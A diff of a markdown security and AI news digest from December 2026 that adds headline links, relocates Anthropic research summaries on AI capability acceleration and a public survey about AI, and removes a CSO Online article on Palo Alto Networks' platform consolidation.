+Like what you heard? Be sure to check out and subscribe to our ⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠Caveat Briefing⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠, a weekly newsletter available exclusively to ⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠N2K Pro⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠ members on ⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠N2K CyberWire’s⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠ website. N2K Pro members receive our Thursday wrap-up covering the latest in privacy, policy, and research news, including incidents, techniques, compliance, trends, and more.
+
+This week’s Caveat Briefing ⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠looks⁠⁠⁠⁠⁠⁠⁠ at a recent investigative report that details how the Chinese have been circumventing chip export controls by partnering with Southeast Asian data centers. Curious about the details? Head over to the ⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠Caveat Briefing⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠ for the full scoop and additional compelling stories.
+
+Got a question you’d like us to answer on our show? You can send your audio file to ⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠caveat@thecyberwire.com⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠. Hope to hear from you.
 
 ### [Contained, and Visible: Bringing Agentic Development Security and Dependency Firewall Into Docker](https://snyk.io/blog/contained-and-visible-bringing-agentic-development-security-and-dependency-firewall-into-docker/)
 2026-12-10 · Snyk Blog · Snyk
@@ -6805,6 +8311,9 @@ Follow our status page for real-time updates on status changes and post-incident
 
 The post GitHub availability report: November 2026 appeared first on The GitHub Blog.
 
+### [OT security and operational resilience leadership insights](https://news.google.com/rss/articles/CBMi1gFBVV95cUxNX2ZKcTRqN2hJVGZTQll4LXhfOW56YUFSSFBtVVBoenIxS082bEYyWDA2ME5DUEswY0lxTFJoMEduOTJSd21wRkVmdU1lRE5zZURFd0FhMGo0ZW9ZeDdSTndUOXQ0Q0V5Z29Nd190c2VqT1dxVE10ZDVuX3ZFNTFJc2FOLXJVRUt0cWFvd0RNOGN4NjIzTk1OMllnQWl1YnlWb2FGRFBZSG8wS0w2cmVFZG9qdVpQNDBfdV9ZTktvZWR1VjBDM29YLXZGS0dHWUE2azVqQVpR?oc=5)
+2026-12-10 · Google News: PwC · PwC
+
 ### [Two days to domain admin: An ARTEX experiment](https://www.sophos.com/en-us/blog/two-days-to-domain-admin-an-artex-experiment)
 2026-12-10 · Sophos Blogs · Sophos
 
@@ -6879,64 +8388,6 @@ Audit who can write to computer objects
 This experiment illustrates why purpose-built offensive frameworks may appeal to attackers: they can coordinate conventional techniques and pursue multi-stage objectives with limited human intervention
 
 Our experiment also demonstrates that ARTEX can chain multiple weaknesses into a successful compromise within a relatively short period. The time required in other environments will depend on available attack paths, defensive controls, and degree of operator involvement
-
-### [Understanding the acceleration in AI capabilities](https://www.anthropic.com/research/acceleration-in-ai-capabilities)
-2026-12-10 · Anthropic Research
-
-> Demis Hassabis has argued recently that humanity is in the “foothills of the singularity”—that we’re likely only a few years away from AI systems that match the full range of...
-
-Charles I. Jones, Johannes Hermle, Benjamin F. Jones, Anton Korinek, Christopher Tonetti, Peter McCrory
-
-The views expressed here are those of the authors and do not necessarily represent the views of Anthropic or The Anthropic Institute.
-
-Demis Hassabis has argued recently that humanity is in the “foothills of the singularity”—that we’re likely only a few years away from AI systems that match the full range of human cognitive abilities. Dario Amodei recently warned, along similar lines, that “the rate of improvement [in AI capabilities] may become staggeringly fast,” at least in the absence of substantial interventions to “pace the frontier.”
-
-This language captures the idea that the world is getting closer to what is called “recursive self-improvement” (RSI), in which AI models autonomously build their own successors. In line with these statements, the evidence indicates that Claude is increasingly speeding up AI research. The latest estimates suggest that AI may now be doubling Anthropic’s overall rate of capabilities progress.
-
-Under what circumstances should we expect the acceleration in AI progress to continue, and where might it take the world if it does? To answer these questions, we use a state-of-the-art model of AI and R&D.
-
-The model features four channels that influence the evolution of AI capabilities:
-
-Research inputs: The key inputs that push AI capabilities forward are researchers and the quantity of computing resources (or “compute”). At any given time, however, these inputs might run into diminishing returns, which would mean that doubling them would result in less than a doubling of AI progress.
-
-Ideas get harder to find: Progress, generally speaking, tends to get harder over time as the low-hanging fruit is picked first. Our model allows this to be true for AI as well.
-
-Automation: Frontier AI models improve over time and take over a rising share of the AI research tasks previously performed by human researchers. This is the key positive feedback loop of AI development: as AI models become more capable, they do more of the work of building better AI.
-
-Weak links: Research tasks are heterogeneous. Some, like coding and mathematics, have turned out to be relatively easy to improve. But it may be harder to make gains on others, such as those involving “research taste” (i.e., good judgment about which new ideas are promising). The overall rate of AI progress is ultimately limited by the “weakest link,” the research task that is hardest to improve.
-
-In our model, the extent to which AI progress speeds up depends on the relative strength of these forces. The feedback from AI automation is dampened by diminishing returns to research inputs and by weak links. The key question is whether this dampened feedback is strong enough to outweigh ideas getting harder to find.
-
-To answer this question, we use a combination of measurement and scenario analysis. Our key outcome measure is the Anthropic Epoch Capabilities Index (AECI), our version of an index originally developed by Epoch AI, a non-profit AI research institute. For channels that we cannot yet quantify precisely, we explore a range of plausible parameter values.
-
-All our numbers are uncertain and, as we explain below, our model could be wrong in various ways. But after studying a wide range of potential scenarios, we find suggestive evidence that humanity could indeed be in the foothills of a dramatic acceleration in AI capabilities. A “country of geniuses in a datacenter” could be coming soon, perhaps much sooner than many authors of this model initially expected.
-
-The chart below shows three sets of possible outcomes from our model, all consistent with past data. The first, constant compute elasticity, shows 108 scenarios that assume compute accounts for a stable share of AI research spending. The second, rising compute elasticity, shows a further 108 scenarios in which compute becomes more important over time. The third, uneven progress, shows three scenarios in which AI research is held back by the tasks that are hardest to improve.
-
-In the 219 scenarios shown in the chart above, AI capabilities improve more rapidly over the next two years than in 2026. But the scenarios vary in how soon and how abruptly humanity develops far more capable AI systems. The majority of the scenarios feature an AECI that exceeds 300 by the end of December 2028, more than 110 points above the current frontier. This rate of progress is double the pace we’ve seen in the past two years.
-
-What would an AECI of 300 mean? Here are two ways to think about it. First, it is at least as far above today’s frontier as today’s frontier is above GPT-2, a 2019 model that could barely string together a few coherent sentences. Second, consider the length of software tasks that AI models can complete with 50 percent success. Historically, each additional 5 points has roughly doubled that time horizon. At 300, it would rise from about a week of human work today to more than 100,000 years by around the end of 2028. This number is obviously so far outside the range of current benchmarks as to be almost meaningless. But that is in some sense the point: 300 AECI points corresponds to a level of intelligence that is plausibly beyond even the best human experts and is hard to comprehend.
-
-There are various ways in which this analysis could prove to be incorrect or misleading. First, the AECI metric itself is a combination of different benchmarks, and the process by which they are combined could result in an inaccurate measure of overall capabilities. Second, progress on past capabilities related to coding and math may not translate well to future capabilities in other domains. Third, the model could provide a misleading impression of the likely effects of this transformation, since intelligence is not GDP. The AECI might imperfectly track the real-world outcomes that people ultimately care about: it’s possible to have rapid improvements in AI without correspondingly rapid, near-term improvements in economy-wide productivity or life expectancy. AI geniuses may come up with ideas for curing cancer, but we’ll still need to run experiments in the real world, prove that the cures work, and obtain regulatory approval. AI will help us overcome bottlenecks and weak links, but how long this will take is a separate question. Finally, our analysis describes what would happen in the absence of measures to pace the frontier. Such efforts could change these dynamics. Anthropic, for example, recently announced that it has delayed the pretraining of its next frontier model, among several other steps that the company is taking to pace the frontier.
-
-Informed by this research, the authors’ subjective guess is that, absent further efforts to pace AI progress, there is a better than even chance that by the end of 2028—roughly two years from now—AI will be vastly more capable than the best humans at most cognitive tasks. That includes not only coding and mathematics, but also cognitive work in biology, medicine, physics, materials science, chip design, robotics, chemistry, and economics. Beyond science, models could be superhuman at creating entertainment, advising on business decisions, managing our finances, helping with our mental health, and providing everyone with an astoundingly good and personalized tutor and life coach. Yet in the wrong hands, these same capabilities could be turned to cyberattacks, designing bioweapons, autonomous drone attacks, and social manipulation. Ensuring that society realizes the benefits of AI while avoiding the harms is of paramount importance.
-
-Our analysis builds on data that Anthropic has already released publicly, and it joins a growing literature that uses such data to study the pace of AI progress. We hope other researchers will test our assumptions, challenge our conclusions, and help identify what further data would be most valuable for us to produce.
-
-For the full paper, read here.
-
-### [Your thoughts on AI, 2026](https://institute.anthropic.com/your-thoughts-on-ai)
-2026-12-10 · Anthropic Research
-
-> Most people (76%) who spoke about economic change in their own lives said that AI had improved their economic circumstances, for example, by helping them land a new job or...
-
-Most people (76%) who spoke about economic change in their own lives said that AI had improved their economic circumstances, for example, by helping them land a new job or launch a side business. A smaller proportion (24%) said AI had left them worse off, such as by losing clients to AI or being laid off after their work was automated.
-
-But when people talked about those around them, the balance flipped: over 80% of those anecdotes were about AI making someone worse off.
-
-People who work in the arts, design, and media were twice as likely as people in other fields to describe AI as a detriment. Software engineers were evenly split: about as many said AI had set them back as said it had moved them forward.
-
-Read full analysisExplore interviews
 
 ### [Updating the alignment and AI R&D risk assessments from our August Risk Report](https://www.anthropic.com/news/risk-report-updates)
 2026-12-10 · Anthropic News
@@ -7041,6 +8492,64 @@ We're continuing to build upon these protections, and will share more about how 
 How people use Claude Duet
 
 We're hearing that customers now run core parts of their work through Claude Duet, such as prioritizing contract negotiations, working through invoices from several locations, or finding gaps in their company's systems. With help carrying that load, they can do their best work.
+
+### [Understanding the acceleration in AI capabilities](https://www.anthropic.com/research/acceleration-in-ai-capabilities)
+2026-12-10 · Anthropic Research
+
+> Demis Hassabis has argued recently that humanity is in the “foothills of the singularity”—that we’re likely only a few years away from AI systems that match the full range of...
+
+Charles I. Jones, Johannes Hermle, Benjamin F. Jones, Anton Korinek, Christopher Tonetti, Peter McCrory
+
+The views expressed here are those of the authors and do not necessarily represent the views of Anthropic or The Anthropic Institute.
+
+Demis Hassabis has argued recently that humanity is in the “foothills of the singularity”—that we’re likely only a few years away from AI systems that match the full range of human cognitive abilities. Dario Amodei recently warned, along similar lines, that “the rate of improvement [in AI capabilities] may become staggeringly fast,” at least in the absence of substantial interventions to “pace the frontier.”
+
+This language captures the idea that the world is getting closer to what is called “recursive self-improvement” (RSI), in which AI models autonomously build their own successors. In line with these statements, the evidence indicates that Claude is increasingly speeding up AI research. The latest estimates suggest that AI may now be doubling Anthropic’s overall rate of capabilities progress.
+
+Under what circumstances should we expect the acceleration in AI progress to continue, and where might it take the world if it does? To answer these questions, we use a state-of-the-art model of AI and R&D.
+
+The model features four channels that influence the evolution of AI capabilities:
+
+Research inputs: The key inputs that push AI capabilities forward are researchers and the quantity of computing resources (or “compute”). At any given time, however, these inputs might run into diminishing returns, which would mean that doubling them would result in less than a doubling of AI progress.
+
+Ideas get harder to find: Progress, generally speaking, tends to get harder over time as the low-hanging fruit is picked first. Our model allows this to be true for AI as well.
+
+Automation: Frontier AI models improve over time and take over a rising share of the AI research tasks previously performed by human researchers. This is the key positive feedback loop of AI development: as AI models become more capable, they do more of the work of building better AI.
+
+Weak links: Research tasks are heterogeneous. Some, like coding and mathematics, have turned out to be relatively easy to improve. But it may be harder to make gains on others, such as those involving “research taste” (i.e., good judgment about which new ideas are promising). The overall rate of AI progress is ultimately limited by the “weakest link,” the research task that is hardest to improve.
+
+In our model, the extent to which AI progress speeds up depends on the relative strength of these forces. The feedback from AI automation is dampened by diminishing returns to research inputs and by weak links. The key question is whether this dampened feedback is strong enough to outweigh ideas getting harder to find.
+
+To answer this question, we use a combination of measurement and scenario analysis. Our key outcome measure is the Anthropic Epoch Capabilities Index (AECI), our version of an index originally developed by Epoch AI, a non-profit AI research institute. For channels that we cannot yet quantify precisely, we explore a range of plausible parameter values.
+
+All our numbers are uncertain and, as we explain below, our model could be wrong in various ways. But after studying a wide range of potential scenarios, we find suggestive evidence that humanity could indeed be in the foothills of a dramatic acceleration in AI capabilities. A “country of geniuses in a datacenter” could be coming soon, perhaps much sooner than many authors of this model initially expected.
+
+The chart below shows three sets of possible outcomes from our model, all consistent with past data. The first, constant compute elasticity, shows 108 scenarios that assume compute accounts for a stable share of AI research spending. The second, rising compute elasticity, shows a further 108 scenarios in which compute becomes more important over time. The third, uneven progress, shows three scenarios in which AI research is held back by the tasks that are hardest to improve.
+
+In the 219 scenarios shown in the chart above, AI capabilities improve more rapidly over the next two years than in 2026. But the scenarios vary in how soon and how abruptly humanity develops far more capable AI systems. The majority of the scenarios feature an AECI that exceeds 300 by the end of December 2028, more than 110 points above the current frontier. This rate of progress is double the pace we’ve seen in the past two years.
+
+What would an AECI of 300 mean? Here are two ways to think about it. First, it is at least as far above today’s frontier as today’s frontier is above GPT-2, a 2019 model that could barely string together a few coherent sentences. Second, consider the length of software tasks that AI models can complete with 50 percent success. Historically, each additional 5 points has roughly doubled that time horizon. At 300, it would rise from about a week of human work today to more than 100,000 years by around the end of 2028. This number is obviously so far outside the range of current benchmarks as to be almost meaningless. But that is in some sense the point: 300 AECI points corresponds to a level of intelligence that is plausibly beyond even the best human experts and is hard to comprehend.
+
+There are various ways in which this analysis could prove to be incorrect or misleading. First, the AECI metric itself is a combination of different benchmarks, and the process by which they are combined could result in an inaccurate measure of overall capabilities. Second, progress on past capabilities related to coding and math may not translate well to future capabilities in other domains. Third, the model could provide a misleading impression of the likely effects of this transformation, since intelligence is not GDP. The AECI might imperfectly track the real-world outcomes that people ultimately care about: it’s possible to have rapid improvements in AI without correspondingly rapid, near-term improvements in economy-wide productivity or life expectancy. AI geniuses may come up with ideas for curing cancer, but we’ll still need to run experiments in the real world, prove that the cures work, and obtain regulatory approval. AI will help us overcome bottlenecks and weak links, but how long this will take is a separate question. Finally, our analysis describes what would happen in the absence of measures to pace the frontier. Such efforts could change these dynamics. Anthropic, for example, recently announced that it has delayed the pretraining of its next frontier model, among several other steps that the company is taking to pace the frontier.
+
+Informed by this research, the authors’ subjective guess is that, absent further efforts to pace AI progress, there is a better than even chance that by the end of 2028—roughly two years from now—AI will be vastly more capable than the best humans at most cognitive tasks. That includes not only coding and mathematics, but also cognitive work in biology, medicine, physics, materials science, chip design, robotics, chemistry, and economics. Beyond science, models could be superhuman at creating entertainment, advising on business decisions, managing our finances, helping with our mental health, and providing everyone with an astoundingly good and personalized tutor and life coach. Yet in the wrong hands, these same capabilities could be turned to cyberattacks, designing bioweapons, autonomous drone attacks, and social manipulation. Ensuring that society realizes the benefits of AI while avoiding the harms is of paramount importance.
+
+Our analysis builds on data that Anthropic has already released publicly, and it joins a growing literature that uses such data to study the pace of AI progress. We hope other researchers will test our assumptions, challenge our conclusions, and help identify what further data would be most valuable for us to produce.
+
+For the full paper, read here.
+
+### [Your thoughts on AI, 2026](https://institute.anthropic.com/your-thoughts-on-ai)
+2026-12-10 · Anthropic Research
+
+> Most people (76%) who spoke about economic change in their own lives said that AI had improved their economic circumstances, for example, by helping them land a new job or...
+
+Most people (76%) who spoke about economic change in their own lives said that AI had improved their economic circumstances, for example, by helping them land a new job or launch a side business. A smaller proportion (24%) said AI had left them worse off, such as by losing clients to AI or being laid off after their work was automated.
+
+But when people talked about those around them, the balance flipped: over 80% of those anecdotes were about AI making someone worse off.
+
+People who work in the arts, design, and media were twice as likely as people in other fields to describe AI as a detriment. Software engineers were evenly split: about as many said AI had set them back as said it had moved them forward.
+
+Read full analysisExplore interviews
 
 ### [How to Reduce Your AI Blast Radius with Automated Remediation](https://www.varonis.com/blog/automated-data-risk-remediation)
 2026-12-10 · Varonis Blog · Varonis
@@ -7229,9 +8738,6 @@ That’s how Varonis turns insight into outcomes: by connecting risk context dir
 ### [Pinnacle Financial Partners Enters Oversold Territory (PNFP)](https://news.google.com/rss/articles/CBMilAFBVV95cUxQNmwyX1gyNldLbFh6clZFZEt3bDVWVHdzVm9iLTJvbURyS1czX0FQbEV4MFI3UmJ3ZktJN2otcV90LW81cEFQQUc2TUY2Q1Z1d094aUpZSTNOOU1NckVmV1c0ZG55WHRjOVdSU1pTRDdjVE56NXkzNVFsRzNxWkFPeHd1cVNyY0h3SE12dlJuel9OVkc3?oc=5)
 2026-12-09 · Google News: NCC Group · NCC Group
 
-### [Top 10 risks in telecommunications 2027](https://news.google.com/rss/articles/CBMitwFBVV95cUxOaVl6SmhJVlNwaHVhemR6M0lGR3pFNDI1Q2RPQkR3UmFJb2RTdlY4ZjJFWGdvd3lNUkFjOTJzZjZERFQ2UHczUHhBWFVRM2o2dUJNQ200TmpKNThLTi1XUlZXeW9waWUwblNUb2tXbnEzQjNjWXg2dGtiVjItU0FYQzRJeHBCMVA2X2NlTkpwMl9hdzR2X2JOWC1qUkEzSk15d0RVRzBmYWV5Sl9yTHQ0SWZ4R0w1WTQ?oc=5)
-2026-12-09 · Google News: EY · EY
-
 ### [Creative coding from algoraves to quantum computing](https://blog.github.com/ai-and-ml/generative-ai/podcast-from-algoraves-to-quantum-computing/)
 2026-12-09 · GitHub Security Blog
 
@@ -7344,6 +8850,9 @@ Ever since the creation of the SSL Internet Protocol by Taher Elgamal while he w
 > This partnership builds on our work with violence prevention experts in our Global Physicians Network and with independent consultants
 
 Effective violence prevention requires understanding the complex pathways to violence and how to intervene. This is why we have partnered with Moonshot⁠(opens in a new window), a global leader in online safety and violence prevention, with more than a decade of experience reaching people at risk of violence and connecting them with support. This partnership builds on our work with violence prevention experts in our Global Physicians Network and with independent consultants. Through its AI Safety Lab⁠(opens in a new window), Moonshot brings this expertise to AI developers to help strengthen how AI systems recognize and respond to signs of potential harm.
+
+### [Alex Zagnetko: Responsible AI practices start with general reasoning and common sense](https://news.google.com/rss/articles/CBMiqwFBVV95cUxPU0FNUjc3ekZlUkVXZlpxRWpfWjJOTy1Dc3RYaUZhUVBOZjZoWmN2UmFPX2VVTzBMc0tQMVdtb0RtZHJ4RE1RTVBUajZ2eV9ncnVLc2FLTnNlQkpMcmFJeW1FaVpCUGhaS3hzY3BNanZ4V1JhQXU3T2FrOXduM3I4eTNtWnpoUnkxelF0Q0dyLUU3MDBDVTR1dVh1OUllZzM2ZjIxcW9xWkp5Xzg?oc=5)
+2026-12-09 · Google News: KPMG · SentinelOne
 
 ### [How Mazda and OpenAI are rethinking automotive design with Astra](https://openai.com/index/mazda-openai-automotive-design-astra)
 2026-12-09 · OpenAI Blog
@@ -8239,6 +9748,9 @@ The researchers shared a list of indicators of compromise (IOCs) to support dete
 ### [10 Leading XDR Platforms for Indian Businesses in 2027](https://news.google.com/rss/articles/CBMijgFBVV95cUxOd3QzWUY2SldJYVhJYjVna2xBc182NjVhZkFud3RYajY1RmpxSEpiOHlBU2haZzhOSWZVYU45bzZjeVV3aHIxR3F3WUd3bmFIQnFudTFNYVZIWEtpeC1fcjRDZWsyUDdxRHFvY19NMVRJem1ZQVVqc3FWa0xUbnlwdS1STVViZ3puVlNtcnlR0gGTAUFVX3lxTE9jUGN1Z0dYUURlR2NBMGdwcndQSGVQUzM1OElwcmt0N1hzeWRrNXFmalkxX0hTbzd4dzM2TVZDUV8tS1J2WlRabFlDMkVGNjMzeUktRU8yU01SbzA0WGxBX0FzSFprNGxVRDlMN19OTlRCYXFPYkM0Z3NGNkxVRmVBWUp5ck9IRnVZU0JrVUdZRlBLUQ?oc=5)
 2026-12-09 · Google News: Trellix · Trellix
 
+### [Narrative Review Finds Wearable Monitoring Lacks Integrated Cardiovascular-Kidney-Metabolic Trials](https://news.google.com/rss/articles/CBMiwAFBVV95cUxQRWx4Y3pIWkxzUXk0alFWWndXWG1XUE1Ib2pXbk9NVG9LcE9Xd1gwdldCTFc3ajJUamt0bW1sMFJpQUYxY1prUlJBZExiUGw5VW4zRzR1VzBwQTQzc1NkQllRTFVnZnNRNzBza0FsTWI2MEFmSlV5eWZOVllnaGh2VFpZNHNsMDBkR25RWng5UWJBUFJjZWV1dzBPbVhvV3VINUJ1c2hHZmJ1d0M0MWpnNXk2Z3RIWHdvY1psUTRVZEQ?oc=5)
+2026-12-09 · Google News: Alert Logic
+
 ### [RAM Price Tracker in Python: 12 Steps, 75 Min](https://news.google.com/rss/articles/CBMidkFVX3lxTE44RzJQNE9rdDBtS3RBXzBkTWtmbGt4cm5udnZOZjBoRmhYVUw2Vm45RkVGaWtQOGN1MFZpSk9hNF85cmVOOHBVUWp5cmdRWjZINHdtVU1obEtqeDZaTGQxNW9ySGhaM3RrWk5qZmxOZUFfaDNwTHc?oc=5)
 2026-12-09 · Google News: Alert Logic
 
@@ -8258,72 +9770,6 @@ It’s a snapshot. These are figures from a single month, and models, chips, and
 It’s incomplete. The headline numbers don’t include training (for one recent flagship model, pretraining works out to about 2.43 watt-hours per query so far, a figure that falls as the model serves more queries), API traffic, building data centers, or manufacturing chips.
 
 It measures queries, not communities. This study doesn’t show our total footprint, or how any particular data center affects a community’s water supply or grid. Because we’ve rented capacity rather than built our own, we don’t have that data.
-
-### [Palo Alto Networks again bets on ‘platformization’ — this time to tame AI risks](https://www.csoonline.com/article/4258227/palo-alto-networks-again-bets-on-platformization-this-time-to-tame-ai-risks.html)
-2026-12-09 · CSO Online · Palo Alto Networks
-
-> Enterprise security is impossible without a tight integration between these, a reality underlined by the arrival of AI as both a threat and a layer of defense
-
-If you’re the CEO of a big cybersecurity company, these are exciting times. Encouraged by high stock prices, a handful of big players are suddenly using M&A to get bigger, and quickly. As the deals grow in number, what began as a feature arms race is starting to resemble a once-in-a-generation technological land grab.
-
-At the center of this vortex is Palo Alto Networks, a vendor still best known for its next-generation firewalling and network security. But after a recent acquisition spree topped by the $21.1 billion eventually paid for CyberArk earlier this year, that company is fast disappearing and something more imposing is emerging in its place.
-
-Palo Alto Networks’ stated mission is “platformization,” an awkward nominalization the company has adopted with zeal. As the company’s website defines the term: “Cybersecurity platformization consolidates multiple tools and processes into a unified platform, moving from isolated solutions to a centralized ecosystem that offers comprehensive protection.”
-
-This replays the perennial all-in-one versus best-of-breed debate but ups the ante. Enterprises have long embraced both approaches, using integrated platforms as core consoles supplemented by specialist tools. Everyone understands this is a trade-off between simpler management and software sprawl, but they do it for a reason — dedicated tools offer the latest capabilities that all-in-one platforms often lack.
-
-Palo Alto Networks argues that the dial has moved. Protecting environments fragmented across multiple tools and data siloes is obsolete and dangerous. It’s not the tools themselves that are the problem but the data, policy engines, and sensors that underpin them. Enterprise security is impossible without a tight integration between these, a reality underlined by the arrival of AI as both a threat and a layer of defense.
-
-Russian doll
-
-To make platformization a reality, Palo Alto Networks set out to build a bigger platform. This explains the recent surge in M&A, which in addition to CyberArk has seen the company splash $3.35 billion for Chronosphere, $4.5 billion for Applied Compute (pending), in addition to a long series of smaller acquisitions.
-
-It already had network security (Strata), cloud and SASE (Prisma), and security operations (Cortex), to which this recent wave added AI runtime security and CyberArk’s identity security (Idira). This has created an assembly line of technologies requiring integration, the danger being that what you end up with is less a platform than an impressive collection of capabilities, each with its own history and codebase. Is this really solving tool sprawl or building a chimera of parts?
-
-According to Palo Alto Networks’ EMEA CSO Scott McKinnon, platformization should be seen a logical response to modern cyberattacks. Typically, these breach multiple systems at different points across the enterprise. Detecting this with independent systems is like wrestling an octopus. The only hope is to build one platform that can connect events to create a bigger picture.
-
-“I don’t think anyone set out to have a fragmented toolset. What we help customers to do is to bring together different capabilities into a consistent operational model. That’s what platformization is about,” says McKinnon. No need to stitch tools together; that job is done by Palo Alto Networks.
-
-“To be clear, we’re not suggesting that all customers just have one platform from Palo Alto Networks. What we’re saying is that they don’t need to have on average 83 tools from 29 vendors, which is what we found in one survey. No customer I’ve spoken to wants to continually add security tools,” he says.
-
-Equally, integration is where platformization risks becoming a Russian doll. McKinnon mentions certificate lifecycle management company Venafi, which Palo Alto Networks acquired as part of CyberArk. “Within five weeks, we had built the Venafi capability into the Strata [network security] platform,” he says. This sounds impressive but CyberArk only acquired Venafi in 2024, which means that it has effectively been integrated twice within barely two years — once by CyberArk, and a second time by Palo Alto Networks.
-
-McKinnon believes that AI has brought the argument for platformization into focus by creating demand for new machine capabilities that must be integrated from the outset. That’s why Palo Alto Networks has spent heavily on AI. “We acquired Portkey to be an AI governance and control plane, Koi Security to look after the agentic endpoint problem, and Protect AI to do red teaming,” he says.
-
-AI, in fact, might be where platformization plays its strongest card. In 2024, the company announced Precision AI, a unified AI engine that operates across Strata, Prisma, Cortex, and Idira to automate threat prevention, SOC investigation, and AI governance. “AI is going the way of cybersecurity 15 years ago but doing it in 15 months,” says McKinnon. AI doesn’t solve every integration problem, McKinnon adds, but it does make it easier to connect disparate data repositories to one another without the need to write complex, deterministic code.
-
-Walled garden
-
-With platformization on the march, it could also be argued that what customers would benefit from is not yet more walled gardens that echo what happened to enterprise applications (Microsoft, Oracle, SAP) a generation ago, but platforms that can integrate third-party tools and innovation.
-
-“The platformization pitch sounds great in a slide deck. One vendor, one console. But I’ve watched teams go all-in on a single platform and then discover that the platform’s weakest module is now their entire defense in that domain,” says Timur Rakhmatullin, senior software engineer at Softline Solutions.
-
-No matter how comprehensive, this is where all-in-one platforms will always have gaps. “If you’re in financial services and your regulatory requirements around data loss prevention are very specific, you probably don’t want the bundled data loss prevention module. You want the specialist tool,” says Rakhmatullin. “The answer is to pick a platform for the core — network, endpoint, identity — and plug in best-of-breed for the domains where your risk profile demands it.”
-
-Unfortunately, business incentives push platforms away from this even though companies such as Palo Alto Networks and rival CrowdStrike talk up developer frameworks, third-party marketplaces, and extensibility through APIs. This is where the idea of an all-in-one platform can start looking like a form of dependency.
-
-“Palo Alto is right about the problem. Siloed security tools make defenders’ jobs harder. Where I disagree is the conclusion that the only fix is buying everything from one vendor,” comments Chuck Doerr, co-founder and CIO of secure enterprise browser company Here.
-
-“We work with global banks whose security stacks are built largely on one major vendor’s products. To defend against one specific browser-borne attack, the bank still needs six separate configurations owned by the messaging, network, endpoint, identity, and security operations teams,” Doerr says. “Every product might have the same brand, but they’re still different products stitched together. Consolidating vendors doesn’t remove the seams. Sometimes it just moves them inside one company, where the customer can’t see them.”
-
-Doerr cites the example of the US Army’s Next Generation Command and Control (NGC2) modernization program, which specifically set out to avoid becoming over-dependent on a single vendor. “This is built on a common data foundation with a modular, open approach so suppliers can be swapped out. They’ve made a deliberate choice against lock-in.”
-
-One platform or one invoice?
-
-In Doerr’s view, what matters is to examine the level of integration you’re getting in return for using one platform.
-
-“Does one policy apply across the acquired products, or do you set rules in each one? Does an event in one product show up as context in the others, or does it arrive as a separate alert? When a new attack technique appears, how many teams and consoles does it take to respond? If the answer is still several, you’ve bought separate tools under one contract,” says Doerr. “If the strategy is to close them off so customers have to buy the rest of the suite, that’s not integration. That’s lock-in.”
-
-The sentiment is echoed by Joe Partlow, CTO of AI SecOps company ReliaQuest, who warns against thinking that new AI capabilities are a killer argument in favor of the all-in-one approach.
-
-“Many vendors are now taking advantage of the AI argument to further extend their lock-in, pressuring customers into using their proprietary AI — and presenting them with a token bill that they have no control over at the end of the month,” he says, adding that AI is simply too new and fast-moving to make judgments about whether one company’s platform will be the best choice in this domain.
-
-It could be that while AI is forcing the consolidation of general capabilities into big platforms, this won’t hold true for AI itself. Here, the best-of-breed tools will still have an edge. You can platformize some things, but not everything.
-
-“There has never been one platform to rule them all in security, and there won’t ever be,” says Partlow.
-
